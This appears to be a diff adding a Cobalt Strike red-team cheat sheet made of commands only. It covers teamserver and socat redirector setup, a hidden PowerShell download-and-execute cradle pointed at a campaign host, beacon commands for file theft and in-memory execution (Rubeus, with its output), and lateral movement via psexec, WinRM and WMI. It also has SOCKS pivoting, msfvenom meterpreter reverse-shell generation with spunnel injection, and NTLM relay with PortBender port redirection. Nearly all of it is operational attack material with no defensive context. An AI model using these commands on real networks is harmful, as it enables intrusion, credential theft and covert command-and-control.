@@ -1,0 +1,73 @@
+sudo apt-get update
+sudo apt-get install openjdk-11-jdk
+sudo apt install proxychains socat
+sudo update-java-alternatives -s java-1.11.0-openjdk-amd64
+sudo ./teamserver 10.10.10.10 "password" [malleable C2 profile]
+./cobaltstrike
+powershell.exe -nop -w hidden -c "IEX ((new-object net.webclient).downloadstring('http://campaigns.example.com/download/dnsback'))"
+sudo apt install socat
+socat TCP4-LISTEN:80,fork TCP4:[TEAM SERVER]:80
+set useragent "SOME AGENT"; # GOOD
+set useragent 'SOME AGENT'; # BAD
+prepend "This is an example;";
+append "here is \"some\" stuff";
+append "more \\ stuff";
+prepend "!@#$%^&*()";
+beacon > ls <C:\Path>
+beacon > cd [directory]
+beacon > rm [file\folder]
+beacon > cp [src] [dest]
+beacon > download [C:\filePath]
+beacon > downloads
+beacon > cancel [*file*]
+beacon > upload [/path/to/file]
+beacon > powershell-import [/path/to/script.ps1]
+beacon > powershell [commandlet][arguments]
+beacon > powerpick [commandlet] [argument]
+beacon > psinject [pid][arch] [commandlet] [arguments]
+beacon > execute-assembly [/path/to/script.exe] [arguments]
+beacon > execute-assembly /home/audit/Rubeus.exe
+[*] Tasked beacon to run .NET program: Rubeus.exe
+[+] host called home, sent: 318507 bytes
+[+] received output:
+______        _
+(_____ \      | |
+_____) )_   _| |__  _____ _   _  ___
+|  __  /| | | |  _ \| ___ | | | |/___)
+| |  \ \| |_| | |_) ) ____| |_| |___ |
+|_|   |_|____/|____/|_____)____/(___/
+v1.4.2
+Beacon Remote Exploits
+======================
+jump [module] [target] [listener]
+psexec x86 Use a service to run a Service EXE artifact
+psexec64 x64 Use a service to run a Service EXE artifact
+psexec_psh x86 Use a service to run a PowerShell one-liner
+winrm x86 Run a PowerShell script via WinRM
+winrm64 x64 Run a PowerShell script via WinRM
+Beacon Remote Execute Methods
+=============================
+remote-exec [module] [target] [command]
+Methods                         Description
+psexec                          Remote execute via Service Control Manager
+winrm                           Remote execute via WinRM (PowerShell)
+wmi                             Remote execute via WMI (PowerShell)
+beacon > socks [PORT]
+beacon > socks [port]
+beacon > socks [port] [socks4]
+beacon > socks [port] [socks5]
+beacon > socks [port] [socks5] [enableNoAuth|disableNoAuth] [user] [password]
+beacon > socks [port] [socks5] [enableNoAuth|disableNoAuth] [user] [password] [enableLogging|disableLogging]
+beacon > browserpivot [pid] [x86|x64]
+beacon > rportfwd [bind port] [forward host] [forward port]
+msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=127.0.0.1 LPORT=4444 -f raw -o /tmp/msf.bin
+beacon> spunnel x64 184.105.181.155 4444 C:\Payloads\msf.bin
+beacon> spunnel_local x64 127.0.0.1 4444 C:\Payloads\msf.bin
+cl.exe /c /GS- hello.c /Fohello.o
+i686-w64-mingw32-gcc -c hello.c -o hello.o
+x86_64-w64-mingw32-gcc -c hello.c -o hello.o
+beacon> socks 1080
+kali> proxychains python3 /usr/local/bin/ntlmrelayx.py -t smb://<IP_TARGET>
+beacon> rportfwd_local 8445 <IP_KALI> 445
+beacon> upload C:\Tools\PortBender\WinDivert64.sys
+beacon> PortBender redirect 445 8445
